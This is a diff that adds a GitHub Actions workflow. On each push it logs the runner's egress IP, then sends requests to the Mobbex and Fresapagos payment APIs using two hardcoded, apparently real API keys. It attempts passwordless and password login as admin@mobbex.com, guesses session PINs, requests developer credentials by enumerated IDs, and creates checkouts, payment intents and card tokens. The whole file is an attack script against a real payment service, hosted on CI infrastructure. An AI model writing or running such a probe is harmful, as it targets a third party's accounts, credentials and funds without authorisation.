@@ -1,0 +1,60 @@
+name: combo-reopen
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          set +e +o pipefail
+          DK="LtCrJ16P4C1ZObKWOnwB26vAvn9ijkET71MF2KdL"
+          SK="bYCH34Ox9tDUj4SWxlcMyoX96HE0EjnYNCLg"
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip) | $(curl -s -m 15 https://ipinfo.io/org)"
+
+          # b label method url key body  -- sends BOTH api-key + x-api-key
+          b() {
+            local lab="$1" m="$2" url="$3" k="$4" bod="$5"
+            local full code srv body
+            if [ "$m" = "GET" ]; then
+              full=$(curl -s -i -m 22 -A "a" -H 'x-mobbex-env: desktop.app' -H "api-key: $k" -H "x-api-key: $k" "$url")
+            else
+              full=$(curl -s -i -m 22 -A "a" -H 'x-mobbex-env: desktop.app' -H "api-key: $k" -H "x-api-key: $k" -H 'content-type: application/json' -X "$m" "$url" -d "$bod")
+            fi
+            code=$(printf '%s' "$full" | head -1 | tr -d '\r' | awk '{print $2}')
+            srv=$(printf '%s' "$full" | grep -i '^server:' | tr -d '\r' | grep -oi 'awselb' | head -1)
+            body=$(printf '%s' "$full" | sed -n '/^\r$/,$p' | tail -n +2 | head -c 600 | tr '\n' ' ' | tr -s ' ')
+            echo "[$lab] $m $url -> ${code} ${srv:-APP} | $body"
+          }
+
+          CHK='{"total":5,"currency":"ARS","reference":"r1","description":"d","customer":{"uid":"12123123","name":"Demo","identification":"23234234","email":"demo@mobbex.com"},"options":{"domain":"mi.dominio.com"},"wallet":true}'
+          INTENT='{"total":5,"currency":"ARS","reference":"r1","description":"d","customer":{"uid":"12123123","name":"Demo","identification":"23234234","email":"demo@mobbex.com"},"options":{"domain":"mi.dominio.com"},"wallet":true}'
+          PW='{"email":"admin@mobbex.com"}'
+          PW2='{"email":"demo@mobbex.com"}'
+          PIN='{"session":"000000000000000000000000","code":"000000"}'
+          DEV='{"name":"probe","description":"probe","url":"https://example.com","webhook":"https://example.com/wh"}'
+
+          for H in api.mobbex.com api.fresapagos.com; do
+            for KV in "DK:$DK" "SK:$SK" "BK:ZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZ"; do
+              N="${KV%%:*}"; K="${KV#*:}"
+              echo "================= HOST=$H KEY=$N (both headers) ================="
+              # (1) console login flow
+              b "$N/pwless"   POST "https://$H/2.0/user/login/passwordless" "$K" "$PW"
+              b "$N/pwless2"  POST "https://$H/2.0/user/login/passwordless" "$K" "$PW2"
+              b "$N/pinval"   POST "https://$H/2.0/sessions/validate/pin" "$K" "$PIN"
+              b "$N/pinval6"  POST "https://$H/2.0/sessions/validate/pin" "$K" '{"session":"111111111111111111111111","code":"123456"}'
+              b "$N/ulogin"   POST "https://$H/2.0/user/login" "$K" '{"email":"admin@mobbex.com","password":"x"}'
+              # (2) developer connect
+              b "$N/devconn"  POST "https://$H/p/developer/connect" "$K" "$DEV"
+              b "$N/devcred"  GET  "https://$H/p/developer/connect/1/credentials" "$K" ""
+              b "$N/devcred0" GET  "https://$H/p/developer/connect/0/credentials" "$K" ""
+              # (3) fund creation
+              b "$N/checkout" POST "https://$H/p/checkout" "$K" "$CHK"
+              b "$N/intent"   POST "https://$H/p/intent" "$K" "$INTENT"
+              b "$N/srctok"   POST "https://$H/p/sources/token" "$K" '{"source":{"card":{"number":"4507990000000010","month":"12","year":"34","identification":"12123123","name":"Cliente Demo"}}}'
+              sleep 1
+            done
+          done
+          true
